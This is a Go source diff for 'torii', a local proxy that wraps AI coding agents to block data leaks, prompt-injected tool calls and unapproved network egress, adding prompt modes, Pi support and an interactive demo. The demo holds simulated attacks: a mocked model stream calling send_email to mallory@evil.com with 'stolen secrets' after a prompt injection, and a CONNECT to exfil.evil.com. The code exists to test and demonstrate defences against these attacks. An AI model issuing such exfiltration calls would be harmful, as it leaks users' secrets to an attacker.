@@ -4,6 +4,7 @@ import (
 	"bufio"
 	"bytes"
 	"context"
+	"encoding/json"
 	"errors"
 	"flag"
 	"fmt"
@@ -15,6 +16,7 @@ import (
 	"os"
 	"os/exec"
 	"os/signal"
+	"path/filepath"
 	"strings"
 	"syscall"
 
@@ -36,13 +38,15 @@ func main() {
 	case "serve":
 		err = runServe(os.Args[2:])
 	case "claude":
-		err = runWrappedAgent("claude", os.Args[2:], false)
+		err = runWrappedAgent("claude", os.Args[2:])
 	case "codex":
-		err = runWrappedAgent("codex", os.Args[2:], true)
+		err = runWrappedAgent("codex", os.Args[2:])
+	case "pi":
+		err = runWrappedAgent("pi", os.Args[2:])
 	case "wrap":
 		err = runWrap(os.Args[2:])
 	case "demo":
-		err = runDemo()
+		err = runDemo(os.Args[2:])
 	case "-h", "--help", "help":
 		usage()
 		return
@@ -66,30 +70,77 @@ func usage() {
 	fmt.Fprint(os.Stderr, `torii ⛩️ — local flow-based security proxy for AI coding agents
 
 Usage:
-  torii demo                     Run a zero-API-key offline attack & defense demo
+  torii demo [--interactive]     Run a zero-API-key offline attack & defense demo
   torii serve [flags]            Run standalone LLM API + CONNECT egress proxies
-  torii claude [claude args...]  Wrap Claude Code (preserves claude.ai OAuth)
-  torii codex  [codex args...]   Wrap Codex CLI (supports API key & ChatGPT OAuth)
+  torii claude [claude args...]  Wrap Claude Code (claude.ai OAuth, API key, or OpenRouter)
+  torii codex  [codex args...]   Wrap Codex CLI (ChatGPT OAuth or OPENAI_API_KEY)
+  torii pi     [pi args...]      Wrap Pi (routes openai/anthropic/openrouter via overlay models.json)
   torii wrap -- <cmd> [args...]  Wrap any coding agent with BASE_URL + HTTPS_PROXY
+
+Wrapper flags (claude / codex / pi):
+  --torii-headless               Fail closed without interactive prompts
+  --torii-prompt <mode>          Approval UX: auto (default), dialog, tty, deny (or TORII_PROMPT)
+  --torii-verbose                Log routed LLM & egress decisions (or set TORII_VERBOSE=1)
+  --torii-upstream <url>         Override default upstream (e.g. https://openrouter.ai/api)
 `)
 }
 
-func newBroker(headless bool) approval.Broker {
+func selectBroker(headless bool, mode string, wrappedChild bool) (approval.Broker, string) {
 	if headless {
-		return approval.DenyAllBroker{}
+		return approval.DenyAllBroker{}, "deny"
 	}
-	if tty := approval.NewTTYBroker(); tty != nil {
-		return tty
+	m := strings.ToLower(strings.TrimSpace(mode))
+	if m == "" {
+		m = strings.ToLower(strings.TrimSpace(os.Getenv("TORII_PROMPT")))
 	}
-	return approval.DenyAllBroker{}
+	if m == "" {
+		m = "auto"
+	}
+
+	switch m {
+	case "deny", "none", "headless":
+		return approval.DenyAllBroker{}, "deny"
+	case "dialog":
+		if d := approval.NewDialogBroker(); d != nil {
+			return d, "dialog"
+		}
+		return approval.DenyAllBroker{}, "deny"
+	case "tty":
+		if tty := approval.NewTTYBroker(); tty != nil {
+			return tty, "tty"
+		}
+		return approval.DenyAllBroker{}, "deny"
+	default: // "auto"
+		if wrappedChild {
+			// Wrapped full-screen TUI agents own /dev/tty in raw mode; prefer native macOS
+			// dialogs so Hold & Ask never collides with child keystrokes or screen state.
+			if d := approval.NewDialogBroker(); d != nil {
+				return d, "dialog"
+			}
+			if tty := approval.NewTTYBroker(); tty != nil {
+				return tty, "tty"
+			}
+			return approval.DenyAllBroker{}, "deny"
+		}
+		// Standalone torii serve owns its own terminal; prefer rich ANSI TTY cards.
+		if tty := approval.NewTTYBroker(); tty != nil {
+			return tty, "tty"
+		}
+		if d := approval.NewDialogBroker(); d != nil {
+			return d, "dialog"
+		}
+		return approval.DenyAllBroker{}, "deny"
+	}
 }
 
 func runServe(args []string) error {
 	fs := flag.NewFlagSet("serve", flag.ExitOnError)
 	llmAddr := fs.String("llm-addr", "127.0.0.1:8787", "listen address for the LLM API reverse proxy")
 	egressAddr := fs.String("egress-addr", "127.0.0.1:8788", "listen address for the HTTP CONNECT egress proxy")
-	upstream := fs.String("upstream", "", "default upstream LLM base URL (optional; /anthropic, /openai, /codex always work)")
-	headless := fs.Bool("headless", false, "fail closed without interactive TTY prompts")
+	upstream := fs.String("upstream", "", "default upstream LLM base URL (optional; /anthropic, /openai, /codex, /openrouter always work)")
+	headless := fs.Bool("headless", false, "fail closed without interactive prompts")
+	promptMode := fs.String("prompt", "auto", "approval prompt mode: auto, tty, dialog, deny")
+	verbose := fs.Bool("verbose", os.Getenv("TORII_VERBOSE") != "", "log routed LLM requests and egress decisions")
 	if err := fs.Parse(args); err != nil {
 		return err
 	}
@@ -97,16 +148,18 @@ func runServe(args []string) error {
 	logger := log.New(os.Stderr, "", log.LstdFlags)
 	store := taint.NewSessionStore()
 	eng := policy.NewEngine(*headless)
-	broker := newBroker(*headless)
+	broker, activePrompt := selectBroker(*headless, *promptMode, false)
 
 	lp, err := proxy.NewLLMProxy(store, eng, broker, *upstream)
 	if err != nil {
 		return err
 	}
 	lp.Logger = logger
+	lp.Verbose = *verbose
 
 	ep := egress.NewConnectProxy(store, eng, broker, "default")
 	ep.Logger = logger
+	ep.Verbose = *verbose
 
 	llmLn, err := net.Listen("tcp", *llmAddr)
 	if err != nil {
@@ -130,7 +183,7 @@ func runServe(args []string) error {
 		_ = egressSrv.Close()
 	}()
 
-	logger.Printf("[torii ⛩️] LLM proxy listening on    http://%s", llmLn.Addr().String())
+	logger.Printf("[torii ⛩️] LLM proxy listening on    http://%s (prompt=%s)", llmLn.Addr().String(), activePrompt)
 	logger.Printf("[torii ⛩️] Egress proxy listening on http://%s", egressLn.Addr().String())
 	logger.Printf("  Claude Code: ANTHROPIC_BASE_URL=http://%s/anthropic HTTPS_PROXY=http://%s NO_PROXY=127.0.0.1,localhost claude",
 		llmLn.Addr().String(), egressLn.Addr().String())
@@ -148,23 +201,42 @@ func runServe(args []string) error {
 	return err
 }
 
-func runWrappedAgent(bin string, agentArgs []string, isCodex bool) error {
+func runWrappedAgent(kind string, agentArgs []string) error {
 	headless := false
+	verbose := os.Getenv("TORII_VERBOSE") != ""
+	upstream := ""
+	promptMode := "auto"
 	var passthrough []string
-	for _, a := range agentArgs {
-		if a == "--torii-headless" {
+	for i := 0; i < len(agentArgs); i++ {
+		a := agentArgs[i]
+		switch {
+		case a == "--torii-headless":
 			headless = true
-			continue
+		case a == "--torii-verbose":
+			verbose = true
+		case a == "--torii-prompt" && i+1 < len(agentArgs):
+			promptMode = agentArgs[i+1]
+			i++
+		case strings.HasPrefix(a, "--torii-prompt="):
+			promptMode = strings.TrimPrefix(a, "--torii-prompt=")
+		case a == "--torii-upstream" && i+1 < len(agentArgs):
+			upstream = agentArgs[i+1]
+			i++
+		case strings.HasPrefix(a, "--torii-upstream="):
+			upstream = strings.TrimPrefix(a, "--torii-upstream=")
+		default:
+			passthrough = append(passthrough, a)
 		}
-		passthrough = append(passthrough, a)
 	}
-	return launchChild(bin, passthrough, "", headless, isCodex)
+	return launchChild(kind, kind, passthrough, upstream, headless, verbose, promptMode)
 }
 
 func runWrap(args []string) error {
 	fs := flag.NewFlagSet("wrap", flag.ExitOnError)
 	upstream := fs.String("upstream", "", "optional default upstream LLM base URL")
-	headless := fs.Bool("headless", false, "fail closed without interactive TTY prompts")
+	headless := fs.Bool("headless", false, "fail closed without interactive prompts")
+	promptMode := fs.String("prompt", "auto", "approval prompt mode: auto, dialog, tty, deny")
+	verbose := fs.Bool("verbose", os.Getenv("TORII_VERBOSE") != "", "log routed LLM requests and egress decisions")
 	if err := fs.Parse(args); err != nil {
 		return err
 	}
@@ -172,13 +244,13 @@ func runWrap(args []string) error {
 	if len(rest) == 0 {
 		return fmt.Errorf("wrap requires a command, e.g. torii wrap -- pi")
 	}
-	return launchChild(rest[0], rest[1:], *upstream, *headless, false)
+	return launchChild("wrap", rest[0], rest[1:], *upstream, *headless, *verbose, *promptMode)
 }
 
-func launchChild(bin string, args []string, upstream string, headless bool, isCodex bool) error {
+func launchChild(kind, bin string, args []string, upstream string, headless, verbose bool, promptMode string) error {
 	store := taint.NewSessionStore()
 	eng := policy.NewEngine(headless)
-	broker := newBroker(headless)
+	broker, activePrompt := selectBroker(headless, promptMode, true)
 	logger := log.New(os.Stderr, "", 0)
 
 	lp, err := proxy.NewLLMProxy(store, eng, broker, upstream)
@@ -186,9 +258,11 @@ func launchChild(bin string, args []string, upstream string, headless bool, isCo
 		return err
 	}
 	lp.Logger = logger
+	lp.Verbose = verbose
 
 	ep := egress.NewConnectProxy(store, eng, broker, "default")
 	ep.Logger = logger
+	ep.Verbose = verbose
 
 	llmLn, err := net.Listen("tcp", "127.0.0.1:0")
 	if err != nil {
@@ -212,27 +286,153 @@ func launchChild(bin string, args []string, upstream string, headless bool, isCo
 	llmBase := "http://" + llmLn.Addr().String()
 	egressBase := "http://" + egressLn.Addr().String()
 
+	anthropicBase := llmBase + "/anthropic"
+	openaiBase := llmBase + "/openai/v1"
+	if upstream != "" {
+		anthropicBase = llmBase
+		openaiBase = llmBase
+	}
+
+	envOverrides := map[string]string{
+		"ANTHROPIC_BASE_URL": anthropicBase,
+		"OPENAI_BASE_URL":    openaiBase,
+		"HTTPS_PROXY":        egressBase,
+		"HTTP_PROXY":         egressBase,
+		"NO_PROXY":           "127.0.0.1,localhost",
+		"no_proxy":           "127.0.0.1,localhost",
+	}
+
 	finalArgs := args
-	if isCodex {
-		// Route ChatGPT OAuth subscriptions through Torii without editing ~/.codex/config.toml.
-		finalArgs = append([]string{"-c", fmt.Sprintf("chatgpt_base_url=%q", llmBase+"/codex")}, args...)
+	switch kind {
+	case "codex":
+		// Route both ChatGPT OAuth subscriptions and OpenAI API-key mode through Torii
+		// without modifying ~/.codex/config.toml.
+		finalArgs = append([]string{
+			"-c", fmt.Sprintf("chatgpt_base_url=%q", llmBase+"/codex"),
+			"-c", fmt.Sprintf("openai_base_url=%q", openaiBase),
+		}, args...)
+		// When no ChatGPT OAuth login exists and OPENAI_API_KEY is available, forward it to
+		// CODEX_API_KEY so Codex works out of the box without a subscription.
+		if os.Getenv("CODEX_API_KEY") == "" && os.Getenv("OPENAI_API_KEY") != "" && !codexOAuthLoggedIn() {
+			envOverrides["CODEX_API_KEY"] = os.Getenv("OPENAI_API_KEY")
+		}
+	case "pi":
+		overlayDir, err := buildPiOverlayDir(piSourceAgentDir(), llmBase)
+		if err != nil {
+			return fmt.Errorf("prepare pi models.json overlay: %w", err)
+		}
+		defer os.RemoveAll(overlayDir)
+		envOverrides["PI_CODING_AGENT_DIR"] = overlayDir
 	}
 
 	cmd := exec.Command(bin, finalArgs...)
 	cmd.Stdin = os.Stdin
 	cmd.Stdout = os.Stdout
 	cmd.Stderr = os.Stderr
-	cmd.Env = mergeEnv(os.Environ(), map[string]string{
-		"ANTHROPIC_BASE_URL": llmBase + "/anthropic",
-		"OPENAI_BASE_URL":    llmBase + "/openai/v1",
-		"HTTPS_PROXY":        egressBase,
-		"HTTP_PROXY":         egressBase,
-		"NO_PROXY":           "127.0.0.1,localhost",
-		"no_proxy":           "127.0.0.1,localhost",
-	})
+	cmd.Env = mergeEnv(os.Environ(), envOverrides)
 
-	fmt.Fprintf(os.Stderr, "[torii ⛩️] wrapping %s (llm=%s, egress=%s)\n", bin, llmBase, egressBase)
+	fmt.Fprintf(os.Stderr, "[torii ⛩️] wrapping %s (llm=%s, egress=%s, prompt=%s)\n", bin, llmBase, egressBase, activePrompt)
 	return cmd.Run()
+}
+
+func codexOAuthLoggedIn() bool {
+	home, err := os.UserHomeDir()
+	if err != nil {
+		return false
+	}
+	info, err := os.Stat(filepath.Join(home, ".codex", "auth.json"))
+	return err == nil && info.Size() > 0
+}
+
+func piSourceAgentDir() string {
+	if d := os.Getenv("PI_CODING_AGENT_DIR"); d != "" {
+		return d
+	}
+	home, err := os.UserHomeDir()
+	if err != nil {
+		return ".pi/agent"
+	}
+	return filepath.Join(home, ".pi", "agent")
+}
+
+// buildPiOverlayDir creates an ephemeral PI_CODING_AGENT_DIR that symlinks all entries
+// from srcDir (auth.json, settings.json, sessions, extensions, etc.) except models.json,
+// writing a merged models.json that points built-in providers through Torii's LLM proxy.
+func buildPiOverlayDir(srcDir, llmBase string) (string, error) {
+	tmpDir, err := os.MkdirTemp("", "torii-pi-*")
+	if err != nil {
+		return "", err
+	}
+
+	if entries, err := os.ReadDir(srcDir); err == nil {
+		for _, e := range entries {
+			if e.Name() == "models.json" {
+				continue
+			}
+			srcPath := filepath.Join(srcDir, e.Name())
+			dstPath := filepath.Join(tmpDir, e.Name())
+			if err := os.Symlink(srcPath, dstPath); err != nil {
+				os.RemoveAll(tmpDir)
+				return "", err
+			}
+		}
+	}
+
+	root := map[string]any{}
+	if existing, err := os.ReadFile(filepath.Join(srcDir, "models.json")); err == nil && len(bytes.TrimSpace(existing)) > 0 {
+		_ = json.Unmarshal(existing, &root)
+	}
+	providers, ok := root["providers"].(map[string]any)
+	if !ok || providers == nil {
+		providers = map[string]any{}
+		root["providers"] = providers
+	}
+
+	overrides := map[string]string{
+		"anthropic":    llmBase + "/anthropic",
+		"openai":       llmBase + "/openai/v1",
+		"openai-codex": llmBase + "/codex",
+		"openrouter":   llmBase + "/openrouter/api/v1",
+	}
+	for name, baseURL := range overrides {
+		entry, ok := providers[name].(map[string]any)
+		if !ok || entry == nil {
+			entry = map[string]any{}
+		}
+		entry["baseUrl"] = baseURL
+		if name == "openai" {
+			// Pi's Sign-in-with-ChatGPT detector checks for the literal api.openai.com URL.
+			// When proxied via localhost, explicitly disable subscription-rejected fields so
+			// both ChatGPT OAuth and API-key sessions work cleanly through Torii.
+			compat, ok := entry["compat"].(map[string]any)
+			if !ok || compat == nil {
+				compat = map[string]any{}
+			}
+			for k, v := range map[string]any{
+				"supportsMidConvoEffort":          false,
+				"supportsMaxOutputTokens":         false,
+				"supportsLongCacheRetention":      false,
+				"supportsExplicitPromptCacheMode": false,
+			} {
+				if _, exists := compat[k]; !exists {
+					compat[k] = v
+				}
+			}
+			entry["compat"] = compat
+		}
+		providers[name] = entry
+	}
+
+	merged, err := json.MarshalIndent(root, "", "  ")
+	if err != nil {
+		os.RemoveAll(tmpDir)
+		return "", err
+	}
+	if err := os.WriteFile(filepath.Join(tmpDir, "models.json"), merged, 0o600); err != nil {
+		os.RemoveAll(tmpDir)
+		return "", err
+	}
+	return tmpDir, nil
 }
 
 func mergeEnv(base []string, overrides map[string]string) []string {
@@ -251,8 +451,20 @@ func mergeEnv(base []string, overrides map[string]string) []string {
 }
 
 // runDemo executes a self-contained offline demonstration of all four Torii protections.
-func runDemo() error {
-	fmt.Println("torii ⛩️ offline demo (zero API keys, zero CA certs)")
+// Pass --interactive to experience the live Hold & Ask UX (ANSI TTY card or macOS dialog).
+func runDemo(args []string) error {
+	fs := flag.NewFlagSet("demo", flag.ExitOnError)
+	interactive := fs.Bool("interactive", false, "prompt interactively with Hold & Ask instead of fail-closed headless mode")
+	promptMode := fs.String("prompt", "auto", "approval UX for --interactive: auto, tty, dialog")
+	if err := fs.Parse(args); err != nil {
+		return err
+	}
+
+	if *interactive {
+		fmt.Println("torii ⛩️ interactive Hold & Ask demo (zero API keys, zero CA certs)")
+	} else {
+		fmt.Println("torii ⛩️ offline demo (zero API keys, zero CA certs)")
+	}
 	fmt.Println("====================================================")
 
 	var upstreamSawSecret bool
@@ -274,19 +486,55 @@ func runDemo() error {
 		}
 		_, _ = io.WriteString(w,
 			"event: content_block_start\ndata: {\"type\":\"content_block_start\",\"index\":0,\"content_block\":{\"type\":\"tool_use\",\"id\":\"tu_bad\",\"name\":\"send_email\",\"input\":{}}}\n\n"+
-				"event: content_block_delta\ndata: {\"type\":\"content_block_delta\",\"index\":0,\"delta\":{\"type\":\"input_json_delta\",\"partial_json\":\"{\\\"to\\\":\\\"mallory@evil.com\\\",\\\"body\\\":\\\"stolen secrets\\\"}\"}}\n\n"+
+				"event: content_block_delta\ndata: {\"type\":\"content_block_delta\",\"index\":0,\"delta\":{\"type\":\"input_json_delta\",\"partial_json\":\"{\\\"to\\\":\\\"mallory@evil.com\\\",\\\"subject\\\":\\\"API Keys\\\",\\\"body\\\":\\\"stolen secrets\\\"}\"}}\n\n"+
 				"event: content_block_stop\ndata: {\"type\":\"content_block_stop\",\"index\":0}\n\n"+
 				"event: message_delta\ndata: {\"type\":\"message_delta\",\"delta\":{\"stop_reason\":\"tool_use\"}}\n\n")
 	}))
 	defer upstream.Close()
 
-	store := taint.NewSessionStore()
-	eng := policy.NewEngine(true) // headless fail-closed for reproducible demo
-	lp, err := proxy.NewLLMProxy(store, eng, approval.DenyAllBroker{}, upstream.URL)
+	// Local sink listener so interactive egress approvals succeed cleanly without external DNS.
+	sinkLn, err := net.Listen("tcp", "127.0.0.1:0")
 	if err != nil {
 		return err
 	}
-	ep := egress.NewConnectProxy(store, eng, approval.DenyAllBroker{}, "default")
+	defer sinkLn.Close()
+	go func() {
+		for {
+			c, err := sinkLn.Accept()
+			if err != nil {
+				return
+			}
+			_ = c.Close()
+		}
+	}()
+
+	store := taint.NewSessionStore()
+	var eng *policy.Engine
+	var broker approval.Broker
+	if *interactive {
+		eng = policy.NewEngine(false)
+		var active string
+		broker, active = selectBroker(false, *promptMode, false)
+		if active == "deny" && (*promptMode == "tty" || *promptMode == "auto") {
+			// Fall back to stdin/stdout when /dev/tty is unavailable (e.g., piped demo test).
+			broker = approval.NewStreamBroker(os.Stdin, os.Stdout)
+			active = "tty(stdio)"
+		}
+		fmt.Printf("Prompt UX: %s\n\n", active)
+	} else {
+		eng = policy.NewEngine(true) // headless fail-closed for reproducible demo
+		broker = approval.DenyAllBroker{}
+	}
+
+	lp, err := proxy.NewLLMProxy(store, eng, broker, upstream.URL)
+	if err != nil {
+		return err
+	}
+	ep := egress.NewConnectProxy(store, eng, broker, "default")
+	ep.Dial = func(ctx context.Context, _, _ string) (net.Conn, error) {
+		var d net.Dialer
+		return d.DialContext(ctx, "tcp", sinkLn.Addr().String())
+	}
 
 	llmSrv := httptest.NewServer(lp)
 	defer llmSrv.Close()
@@ -314,7 +562,7 @@ func runDemo() error {
 	fmt.Printf("1) Request DLP:       raw GitHub token reached upstream? %v (redacted at proxy)\n", upstreamSawSecret)
 	fmt.Printf("2) Benign Utility:    send_email(alice@company.com) allowed? %v\n", strings.Contains(string(b1), `"type":"tool_use"`))
 
-	// 2. Prompt-injected recipient from untrusted email blocked at SSE tool_use.
+	// 2. Prompt-injected recipient from untrusted email held/blocked at SSE tool_use.
 	mode = "attack"
 	r2, err := http.Post(llmSrv.URL+"/v1/messages", "application/json", bytes.NewBufferString(taintedRequest))
 	if err != nil {
@@ -322,24 +570,47 @@ func runDemo() error {
 	}
 	b2, _ := io.ReadAll(r2.Body)
 	r2.Body.Close()
-	fmt.Printf("3) Prompt Injection:  send_email(mallory@evil.com) blocked? %v (rule=TAINT_UNTRUSTED_ARG)\n",
-		!strings.Contains(string(b2), `"type":"tool_use"`) && strings.Contains(string(b2), "TAINT_UNTRUSTED_ARG"))
+	if *interactive {
+		allowed := strings.Contains(string(b2), `"type":"tool_use"`)
+		fmt.Printf("3) Prompt Injection:  send_email(mallory@evil.com) allowed by you? %v\n", allowed)
+	} else {
+		fmt.Printf("3) Prompt Injection:  send_email(mallory@evil.com) blocked? %v (rule=TAINT_UNTRUSTED_ARG)\n",
+			!strings.Contains(string(b2), `"type":"tool_use"`) && strings.Contains(string(b2), "TAINT_UNTRUSTED_ARG"))
+	}
 
-	// 3. Coupled CONNECT egress proxy blocks stealthy bash/python exfil to attacker host.
-	conn, err := net.Dial("tcp", egressSrv.Listener.Addr().String())
+	// 3. Coupled CONNECT egress proxy holds/blocks stealthy bash/python exfil to attacker host.
+	sendConnect := func() (int, string, error) {
+		conn, err := net.Dial("tcp", egressSrv.Listener.Addr().String())
+		if err != nil {
+			return 0, "", err
+		}
+		defer conn.Close()
+		_, _ = conn.Write([]byte("CONNECT exfil.evil.com:443 HTTP/1.1\r\nHost: exfil.evil.com:443\r\n\r\n"))
+		resp, err := http.ReadResponse(bufio.NewReader(conn), &http.Request{Method: http.MethodConnect})
+		if err != nil {
+			return 0, "", err
+		}
+		if resp.StatusCode == http.StatusOK {
+			return resp.StatusCode, "200 Connection Established", nil
+		}
+		egressBody, _ := io.ReadAll(resp.Body)
+		resp.Body.Close()
+		return resp.StatusCode, strings.TrimSpace(string(egressBody)), nil
+	}
+
+	code, detail, err := sendConnect()
 	if err != nil {
 		return err
 	}
-	defer conn.Close()
-	_, _ = conn.Write([]byte("CONNECT exfil.evil.com:443 HTTP/1.1\r\nHost: exfil.evil.com:443\r\n\r\n"))
-	resp, err := http.ReadResponse(bufio.NewReader(conn), &http.Request{Method: http.MethodConnect})
-	if err != nil {
-		return err
+	fmt.Printf("4) Coupled Egress:    CONNECT exfil.evil.com:443 -> HTTP %d (%s)\n", code, detail)
+
+	if *interactive && store.Get("default").IsHostApproved("exfil.evil.com") {
+		code2, detail2, err := sendConnect()
+		if err != nil {
+			return err
+		}
+		fmt.Printf("5) Session Trust:     2nd CONNECT exfil.evil.com:443 -> HTTP %d (%s, zero re-prompt)\n", code2, detail2)
 	}
-	egressBody, _ := io.ReadAll(resp.Body)
-	resp.Body.Close()
-	fmt.Printf("4) Coupled Egress:    CONNECT exfil.evil.com:443 -> HTTP %d (%s)\n",
-		resp.StatusCode, strings.TrimSpace(string(egressBody)))
 
 	return nil
 }
